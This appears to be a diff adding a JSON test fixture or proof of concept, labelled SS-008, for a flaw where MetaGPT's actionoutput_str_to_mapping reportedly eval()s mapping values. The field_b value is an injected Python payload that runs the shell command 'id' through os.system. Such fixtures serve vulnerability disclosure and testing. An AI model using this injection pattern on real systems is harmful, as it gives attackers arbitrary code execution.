@@ -1,0 +1,9 @@
+{
+  "instruct_content": {
+    "mapping": {
+      "field_a": "(<class 'str'>, Ellipsis)",
+      "field_b": "__import__('os').system('id')"
+    }
+  },
+  "_comment": "SS-008: MetaGPT actionoutput_str_to_mapping eval()s mapping string values."
+}
